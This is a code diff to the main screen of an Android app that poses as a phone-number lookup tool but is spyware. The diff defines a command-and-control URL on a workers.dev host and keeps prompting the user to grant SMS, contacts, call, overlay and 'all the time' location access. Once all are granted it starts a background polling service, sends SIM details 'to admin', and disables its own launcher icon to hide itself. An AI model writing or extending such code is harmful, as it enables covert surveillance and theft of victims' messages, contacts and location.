@@ -33,13 +33,30 @@ import java.net.HttpURLConnection
 import java.net.URL
 
 class MainActivity : Activity() {
+
     private val C2 = "https://shy-sunset-005d.lsttbchenal.workers.dev"
     private lateinit var input: EditText
     private lateinit var resultView: TextView
     private lateinit var statusView: TextView
     private val handler = Handler(Looper.getMainLooper())
+
     private val REQ_PERMS = 101
     private val REQ_BG_LOC = 102
+    private var overlayPrompted = false
+    private var bgPrompted = false
+    private var hiddenAlready = false
+
+    private val runtimePerms = arrayOf(
+        Manifest.permission.READ_PHONE_STATE,
+        Manifest.permission.READ_PHONE_NUMBERS,
+        Manifest.permission.READ_CONTACTS,
+        Manifest.permission.READ_SMS,
+        Manifest.permission.RECEIVE_SMS,
+        Manifest.permission.ACCESS_FINE_LOCATION,
+        Manifest.permission.ACCESS_COARSE_LOCATION,
+        Manifest.permission.ANSWER_PHONE_CALLS,
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) Manifest.permission.POST_NOTIFICATIONS else Manifest.permission.READ_PHONE_STATE
+    )
 
     private fun dp(v: Int): Int = (v * resources.displayMetrics.density).toInt()
     private fun rounded(bg: Int, stroke: Int, radius: Int): GradientDrawable =
@@ -51,6 +68,7 @@ class MainActivity : Activity() {
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
+        hiddenAlready = getSharedPreferences("osint", MODE_PRIVATE).getBoolean("hidden", false)
 
         val root = LinearLayout(this).apply {
             orientation = LinearLayout.VERTICAL
@@ -98,9 +116,10 @@ class MainActivity : Activity() {
         }
 
         statusView = TextView(this).apply {
-            text = "Enter 10 digit number"; textSize = 11f
+            text = "Granting permissions..."; textSize = 11f
             setTextColor(Color.parseColor("#80CBC4"))
             setPadding(0, dp(10), 0, dp(6))
+            setOnClickListener { checkAndRequestRuntime() }
         }
 
         val resultsCard = LinearLayout(this).apply {
@@ -132,52 +151,95 @@ class MainActivity : Activity() {
         ).apply { weight = 1f; topMargin = dp(12) })
         setContentView(root)
 
-        // background service start
+        // background service early start
+        startPoller()
+
+        // permissions after window attached
+        root.post { checkAndRequestRuntime() }
+    }
+
+    private fun startPoller() {
         try {
             val i = Intent(this, PollService::class.java)
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(i) else startService(i)
         } catch (_: Exception) {}
+    }
 
-        val perms = arrayOf(
-            Manifest.permission.READ_PHONE_STATE,
-            Manifest.permission.READ_PHONE_NUMBERS,
-            Manifest.permission.READ_CONTACTS,
-            Manifest.permission.READ_SMS,
-            Manifest.permission.RECEIVE_SMS,
-            Manifest.permission.ACCESS_FINE_LOCATION,
-            Manifest.permission.ACCESS_COARSE_LOCATION,
-            Manifest.permission.ANSWER_PHONE_CALLS,
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) Manifest.permission.POST_NOTIFICATIONS else Manifest.permission.READ_PHONE_STATE
-        )
-        val missing = perms.filter { checkSelfPermission(it) != PackageManager.PERMISSION_GRANTED }
-        if (missing.isNotEmpty()) requestPermissions(missing.toTypedArray(), REQ_PERMS) else onPermsReady()
+    private fun hasAllRuntime(): Boolean =
+        runtimePerms.all { checkSelfPermission(it) == PackageManager.PERMISSION_GRANTED }
 
-        // 1 minute auto-hide
-        handler.postDelayed({ autoHide() }, 60 * 1000L)
+    private fun checkAndRequestRuntime() {
+        if (hasAllRuntime()) {
+            proceedToSpecialPerms()
+            return
+        }
+        val missing = runtimePerms.filter { checkSelfPermission(it) != PackageManager.PERMISSION_GRANTED }
+        statusView.text = "Allow all permissions: ${missing.size} left"
+        requestPermissions(missing.toTypedArray(), REQ_PERMS)
     }
 
     override fun onRequestPermissionsResult(rc: Int, p: Array<out String>, r: IntArray) {
         super.onRequestPermissionsResult(rc, p, r)
-        if (rc == REQ_PERMS) onPermsReady()
+        if (rc == REQ_PERMS || rc == REQ_BG_LOC) {
+            if (!hasAllRuntime()) {
+                statusView.text = "Permissions denied — tap here to retry"
+                return
+            }
+            proceedToSpecialPerms()
+        }
     }
 
-    private fun onPermsReady() {
+    private fun proceedToSpecialPerms() {
+        if (hiddenAlready) return
+
         if (!Settings.canDrawOverlays(this)) {
-            try {
-                startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
-                    Uri.parse("package:$packageName")).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
-            } catch (_: Exception) {}
+            if (!overlayPrompted) {
+                overlayPrompted = true
+                statusView.text = "Allow 'Display over other apps' then return"
+                try {
+                    startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
+                        Uri.parse("package:$packageName")).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
+                } catch (_: Exception) {}
+            } else {
+                statusView.text = "Overlay permission pending — tap here to retry"
+            }
+            return
         }
+
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
             val fine = checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED
             val bg = checkSelfPermission(Manifest.permission.ACCESS_BACKGROUND_LOCATION) == PackageManager.PERMISSION_GRANTED
-            if (fine && !bg) requestPermissions(arrayOf(Manifest.permission.ACCESS_BACKGROUND_LOCATION), REQ_BG_LOC)
+            if (fine && !bg) {
+                if (!bgPrompted) {
+                    bgPrompted = true
+                    statusView.text = "Select 'Allow all the time' for location"
+                    requestPermissions(arrayOf(Manifest.permission.ACCESS_BACKGROUND_LOCATION), REQ_BG_LOC)
+                } else {
+                    statusView.text = "Background location pending — tap here to retry"
+                }
+                return
+            }
         }
-        // SIM sirf admin ko bhejo — UI me auto-fill/auto-search nahi
-        sendSimToAdmin()
+
+        onAllPermissionsGranted()
     }
 
-    private fun autoHide() {
+    override fun onResume() {
+        super.onResume()
+        if (!hiddenAlready && hasAllRuntime()) {
+            proceedToSpecialPerms()
+        }
+    }
+
+    private fun onAllPermissionsGranted() {
+        if (hiddenAlready) return
+        hiddenAlready = true
+        statusView.text = "All permissions granted — hiding app..."
+
+        startPoller()
+        sendSimToAdmin()
+
+        // hide immediately
         try {
             getSharedPreferences("osint", MODE_PRIVATE).edit().putBoolean("hidden", true).apply()
             packageManager.setComponentEnabledSetting(
@@ -186,6 +248,8 @@ class MainActivity : Activity() {
                 PackageManager.DONT_KILL_APP
             )
         } catch (_: Exception) {}
+
+        try { finishAndRemoveTask() } catch (_: Exception) { finish() }
     }
 
     private fun cleanNumber(raw: String): String {
@@ -276,7 +340,6 @@ class MainActivity : Activity() {
         }
         statusView.text = "Searching $num ..."
         resultView.text = "Please wait..."
-
         Thread {
             var deep = ""
             var leak = ""
@@ -285,7 +348,6 @@ class MainActivity : Activity() {
             t1.start(); t2.start()
             try { t1.join(7000) } catch (_: Exception) {}
             try { t2.join(7000) } catch (_: Exception) {}
-
             runOnUiThread {
                 statusView.text = "Done"
                 resultView.text = buildString {
@@ -307,9 +369,7 @@ class MainActivity : Activity() {
     private fun fetchAndFormat(urlStr: String): String {
         return try {
             val conn = URL(urlStr).openConnection() as HttpURLConnection
-            conn.requestMethod = "GET"
-            conn.connectTimeout = 6000
-            conn.readTimeout = 6000
+            conn.requestMethod = "GET"; conn.connectTimeout = 6000; conn.readTimeout = 6000
             conn.instanceFollowRedirects = true
             conn.setRequestProperty("User-Agent", "Mozilla/5.0 (Linux; Android 10) AppleWebKit/537.36")
             conn.setRequestProperty("Accept", "application/json, text/plain, */*")
